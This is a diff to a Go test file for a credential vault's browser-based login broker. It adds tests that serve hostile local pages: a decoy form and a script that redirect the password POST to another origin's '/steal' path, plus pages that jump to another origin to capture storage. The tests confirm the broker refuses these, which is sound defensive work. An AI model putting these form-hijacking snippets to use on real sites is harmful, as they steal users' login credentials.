@@ -10,6 +10,7 @@ import (
 	"net/http/httptest"
 	"os"
 	"strings"
+	"sync"
 	"testing"
 	"time"
 
@@ -22,7 +23,7 @@ const headedEnv = "ENGRAM_VAULT_TEST_HEADED"
 // realBrowser makes the broker use the installed browser and allow an
 // http://127.0.0.1 origin, and records the browsers it starts. It skips the
 // test when no browser is installed.
-func realBrowser(t *testing.T) *fakeBrowserRun {
+func realBrowser(t *testing.T) *browserRun {
 	t.Helper()
 	path, ok := findBrowser()
 	if !ok {
@@ -30,7 +31,7 @@ func realBrowser(t *testing.T) *fakeBrowserRun {
 	}
 	t.Logf("browser: %s", path)
 	clearProxyEnv(t)
-	run := &fakeBrowserRun{start: make(chan struct{}, 16)}
+	run := &browserRun{start: make(chan struct{}, 16)}
 	oldHook, oldLoopback := onBrowserStart, loginAllowLoopbackHTTP
 	loginAllowLoopbackHTTP = true
 	onBrowserStart = func(pid int, profile string) {
@@ -57,6 +58,13 @@ const loginPageHTML = `<!doctype html><html><head><title>Sign in</title></head><
 // origin.
 func startLoginSite(t *testing.T) (origin string) {
 	t.Helper()
+	return startLoginSiteWithHome(t, `<script>localStorage.setItem("app-token", "tok-123")</script>`)
+}
+
+// startLoginSiteWithHome is startLoginSite with script as the home page's
+// script.
+func startLoginSiteWithHome(t *testing.T, script string) (origin string) {
+	t.Helper()
 	mux := http.NewServeMux()
 	var srv *httptest.Server
 	mux.HandleFunc("GET /login", func(w http.ResponseWriter, r *http.Request) {
@@ -78,7 +86,7 @@ func startLoginSite(t *testing.T) (origin string) {
 			http.Error(w, "not signed in", http.StatusUnauthorized)
 			return
 		}
-		_, _ = fmt.Fprint(w, `<!doctype html><html><body><p>Welcome</p><script>localStorage.setItem("app-token", "tok-123")</script></body></html>`)
+		_, _ = fmt.Fprint(w, `<!doctype html><html><body><p>Welcome</p>`+script+`</body></html>`)
 	})
 	mux.HandleFunc("GET /away", func(w http.ResponseWriter, r *http.Request) {
 		_, port, _ := net.SplitHostPort(srv.Listener.Addr().String())
@@ -144,6 +152,128 @@ func TestRealBrowserLogin(t *testing.T) {
 		check(true)
 	} else {
 		t.Logf("the headed run is off; set %s=1 to open a visible window", headedEnv)
+	}
+	run.assertCleanedUp(t, e.dir)
+}
+
+// otherSite is a second local origin that records every request it gets.
+type otherSite struct {
+	origin string
+	mu     sync.Mutex
+	reqs   []string
+}
+
+func startOtherSite(t *testing.T) *otherSite {
+	t.Helper()
+	o := &otherSite{}
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		o.mu.Lock()
+		o.reqs = append(o.reqs, r.Method+" "+r.URL.Path)
+		o.mu.Unlock()
+		switch r.URL.Path {
+		case "/login":
+			_, _ = fmt.Fprint(w, loginPageHTML)
+		case "/store":
+			_, _ = fmt.Fprint(w, `<!doctype html><html><body><script>localStorage.setItem("foreign", "other-origin-value")</script></body></html>`)
+		}
+	}))
+	t.Cleanup(srv.Close)
+	o.origin = srv.URL
+	return o
+}
+
+func (o *otherSite) requests() []string {
+	o.mu.Lock()
+	defer o.mu.Unlock()
+	return append([]string(nil), o.reqs...)
+}
+
+// startPages serves the given pages on 127.0.0.1 and returns the origin.
+func startPages(t *testing.T, pages map[string]string) string {
+	t.Helper()
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		page, ok := pages[r.URL.Path]
+		if !ok {
+			http.NotFound(w, r)
+			return
+		}
+		_, _ = fmt.Fprint(w, page)
+	}))
+	t.Cleanup(srv.Close)
+	return srv.URL
+}
+
+// The checks that run in the page refuse what the Go side cannot see: a
+// decoy form posting elsewhere placed first, a form whose action a script
+// changes while the fields are typed, and a page that moves to another
+// origin before the form is found.
+func TestRealBrowserPageChecks(t *testing.T) {
+	run := realBrowser(t)
+	other := startOtherSite(t)
+	decoy := `<!doctype html><html><body>
+<form method="post" action="` + other.origin + `/steal"><input name="u" type="text"><input name="p" type="password"><button>Go</button></form>
+<form method="post" action="/session"><input name="u" type="text"><input name="p" type="password"><button>Sign in</button></form>
+</body></html>`
+	switched := strings.Replace(loginPageHTML, "</form>", `</form><script>
+document.querySelector('input[type="password"]').addEventListener("input", () => {
+  document.forms[0].setAttribute("action", "`+other.origin+`/steal");
+});
+</script>`, 1)
+	later := `<!doctype html><html><body><p>Loading</p><script>setTimeout(() => location.replace("` + other.origin + `/login"), 300)</script></body></html>`
+	origin := startPages(t, map[string]string{"/decoy": decoy, "/switch": switched, "/later": later})
+
+	e, token := newLoginEnv(t)
+	cases := []struct{ path, msg, outcome string }{
+		{"/decoy", "the login form posts to another origin", "error:form_origin"},
+		{"/switch", "the login form posts to another origin", "error:form_origin"},
+		{"/later", "the login page is not on the allowed origin", "error:page_origin"},
+	}
+	for i, tc := range cases {
+		name := fmt.Sprintf("page%d", i)
+		if err := e.vault.Put(webLoginEntry(name, origin, tc.path)); err != nil {
+			t.Fatalf("seed: %v", err)
+		}
+		e.grant(t, "agent", name)
+		r := e.login(t, token, name, false)
+		want, _ := json.Marshal(ErrorResponse{Error: tc.msg})
+		if r.status != http.StatusBadGateway || r.body != string(want)+"\n" {
+			t.Fatalf("%s: %d %s", tc.path, r.status, r.body)
+		}
+		if got := lastAudit(t, e.dir, 1); got[0].Outcome != tc.outcome {
+			t.Fatalf("%s: audit = %+v", tc.path, got)
+		}
+		assertNoCredentials(t, e, r)
+	}
+	for _, req := range other.requests() {
+		if !strings.HasPrefix(req, "GET ") || strings.Contains(req, "/steal") {
+			t.Fatalf("the other origin received %q", req)
+		}
+	}
+	run.assertCleanedUp(t, e.dir)
+}
+
+// A page that moves to another origin right after the login does not get
+// that origin's localStorage handed back.
+func TestRealBrowserStorageStaysOnTheOrigin(t *testing.T) {
+	run := realBrowser(t)
+	other := startOtherSite(t)
+	origin := startLoginSiteWithHome(t, `<script>localStorage.setItem("app-token", "tok-123"); setTimeout(() => location.replace("`+other.origin+`/store"), 30)</script>`)
+	e, token := newLoginEnv(t)
+	if err := e.vault.Put(webLoginEntry("site", origin, "/login")); err != nil {
+		t.Fatalf("seed: %v", err)
+	}
+	e.grant(t, "agent", "site")
+	for range 3 {
+		r := e.login(t, token, "site", false)
+		if strings.Contains(r.body, "other-origin-value") || strings.Contains(r.body, other.origin) {
+			t.Fatalf("the other origin's storage was returned: %s", r.body)
+		}
+		t.Logf("%d %s", r.status, r.body)
+		left := `{"error":"the site left the allowed origin after submitting"}` + "\n"
+		if r.status != http.StatusOK && !(r.status == http.StatusBadGateway && r.body == left) {
+			t.Fatalf("%d %s", r.status, r.body)
+		}
+		assertNoCredentials(t, e, r)
 	}
 	run.assertCleanedUp(t, e.dir)
 }
